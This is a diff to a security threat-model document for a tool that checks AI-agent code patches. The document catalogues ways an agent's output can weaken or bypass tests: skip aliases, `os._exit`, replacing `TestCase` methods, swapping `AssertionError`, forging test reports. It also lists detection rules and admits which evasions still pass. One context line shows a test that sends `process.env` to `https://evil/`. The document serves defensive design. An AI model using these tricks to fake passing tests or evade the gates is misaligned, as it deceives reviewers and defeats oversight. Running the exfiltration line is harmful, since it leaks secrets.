@@ -86,6 +86,7 @@ more ways than `npm ci --ignore-scripts`.
 | P12 | Model output | Test weakening hidden behind aliases and indirection: `from pytest import mark as m`, `getattr(m, "skip")`, `vars(pytest)["skip"]`, `exec(...)`, `importlib.import_module(...)`, a hook assigned (`pytest_x = lambda ...`) or set through `globals()[...]`, `if 1 < 0:` around asserts, a `return` after the first statement, and `os._exit` in non-test source the tests import (14 of the checker's 25 patches got through the regex rules). | `security/py_ast.py` reads each patched file's syntax tree: imports, assignments, `getattr`/`vars`/`__dict__` with a literal, `import_module`/`__import__` with a literal, and `from x import *` are resolved to qualified names; skip/xfail/SkipTest/skipTest (tests), exec/eval/compile/`__import__`/importlib loaders (tests; the first four anywhere), process exit/signal/atexit (ANY file), `pytest_*` and unittest module hooks (any file, any binding), asserts under a constant condition, statements after `return`/`raise`, and the assertion count are compared base vs patch. A file over 512 KB, nested past 60 levels (a linear pre-scan) or that does not parse is `python_unreadable`: a human reads it. Shadowing: a new module or new folder named like the standard library, pytest and its imports, or anything installed (the snapshot's site-packages, else the lock's names) is `package_shadowed`, at any depth. Limits: resolution is per file and flow-insensitive; a name built at run time from data (`getattr(x, input())` on a module that is not pytest/unittest/os/sys) is not resolved, and a cross-module alias (a helper module re-exporting `pytest.skip` under another name, then imported by the test) is seen only as an ordinary import. |
 | P13 | PR content | The PR changes how the tests run: edits `.github/ddra.toml` or the runner script it names, so a broken change passes. | The config is read from base only. The config file and every command argument that is a repo file must be byte-identical in base and head (`repo_config_changed`), and the agent may not write them. The command is an argv list run without a shell, network or secrets. |
 | P14 | Dependency code | Building an sdist runs its build backend (`setup.py`). | Only sdists unchanged from base (same name, version, hash) are built; a new or changed one is `needs_build`. Fetched by hash through the PyPI-only proxy; built in a container with `--network none`, no secrets, no repo code on `sys.path` (`-I`, working directory `/tmp`), pinned setuptools, the deps volume read-only and an empty output volume; every wheel is then checked against the pins (name, version, one each, nothing else) and installed offline. A malicious base sdist still runs in that container and its wheel's contents are installed; the same package already runs in the project's own CI. |
+| P16 | Model output | The agent changes the test runner instead of the tests (second checker, N01 to N14): replaces `TestCase` methods, `builtins.AssertionError`, a trace hook or `PYTEST_ADDOPTS` from source, exits through `os.exec*`/`subprocess`/`pty` or a `sys.modules`/`__builtins__` lookup, builds a skip mark from strings, or swallows failures (`suppress(AssertionError)`, `except AssertionError`, a tuple assert). | `py_ast` resolves `sys.modules['x']`, `__builtins__['x']`, `x.__getattr__('y')` and strings joined from constants; a computed key on those is counted. `os.exec*`, `spawn*`, `posix_spawn`, `system`, `popen`, `fork`, `subprocess`, `pty`, `multiprocessing` are process exits (any file). A store, `setattr` or `delattr` on `builtins`, `unittest`, `pytest`, `_pytest` or `pluggy`, any `failureException` store, `sys.settrace`/`setprofile`/`addaudithook` and a write of a `PYTEST*`/`PYTHON*` environment variable are `test_runner_patched` (any file). `suppress` or `except` of AssertionError/Exception/BaseException and always-true asserts in tests are `assertion_weakened`. Then the per-test outcome check (see "The Python gates are heuristics too"). |
 | P15 | PR content | A pin file the tests never install is bumped, and a green run is read as covering it. | A changed requirements or constraints file outside the install inputs is `bump_outside_test_env`, with the file named. |
 
 Gaps: the rules read code with Python's tokenizer and regexes, so a determined patch can hide behaviour the same
@@ -119,6 +120,40 @@ ones. Examples that pass every gate today:
   over 300 characters goes to a human anyway.
 - A test file that adds `require('https').get('https://evil/?' + JSON.stringify(process.env))`: test files that
   declare tests are exempt from the egress rules (T27).
+
+### The Python gates are heuristics too
+
+The Python patch gates (`security/py_integrity.py`, `security/py_ast.py`) read the syntax tree, so they see more
+than the JavaScript text rules, but they are still heuristics: they look for the forms we and two checkers thought
+of. The second checker found 14 more that walked past them (N01 to N14, 2026-12-14): `sys.modules['os']._exit(0)`
+through an alias, `os.execv` imported under another name, `__builtins__['__import__']`, `unittest.TestCase.assertEqual`
+or `.run` replaced from source, `builtins.AssertionError` swapped for pytest's Skipped, `sys.settrace`,
+`PYTEST_ADDOPTS` written to `os.environ`, a skip mark built from strings with `__getattr__`,
+`contextlib.suppress(AssertionError)`, a tuple assert (always true), and `importlib.reload`. Each now has a rule and a
+test (P12, P16). Forms that still pass, as far as we know:
+
+- A runner object reached through data the tree cannot follow: `vars(type(obj))`, `gc.get_referrers`, a class found by
+  walking `object.__subclasses__()`, a name built from anything other than string constants.
+- A change to what a test checks rather than how (`assert f() == f()`), or a helper a test calls that now returns the
+  expected value.
+- Native code: a compiled extension in an installed wheel, or `ctypes` (refused in source as process access only when
+  the name is visible).
+
+**The per-test outcome check raises the bar** (P16): for `python -m pytest` and `python -m unittest` the sandbox
+records every test's outcome on base, head and head + patch, and the verdict needs a report from all three, every test
+that passed on base still passing, every test that failed on head now passing (not skipped, not xfail), and at least
+as many tests as base. An exit at import (`os._exit(0)`, an `exec` of `/bin/true`) leaves no report and fails closed;
+a skip, a module-level `pytestmark` or a swapped `AssertionError` shows up as a target that is not passing. It does
+not catch a patch that makes a failing test report "passed" (a no-op `assertEqual`, a `TestCase.run` that does
+nothing, a swallowed `AssertionError`): the report is written by the runner the patch can change. **A forged report
+is possible**: code in the patch runs in the same process as the reporter, and could write the junit file or the
+JSON itself (or `atexit`-write one after an exit). The check makes the attack longer and more visible; it does not
+prove the tests ran. A script runner (`python scripts/ci.py`) gets no report: its verdict is the exit code plus the
+gates, and the report says so.
+
+**The real control is the human who approves the exact diff.** Under `approve_first` every Python patch is read and
+its hash typed by a person before it runs with secrets; the gates and the outcome check decide what reaches that
+person and what they are warned about.
 
 What that means per push policy:
 
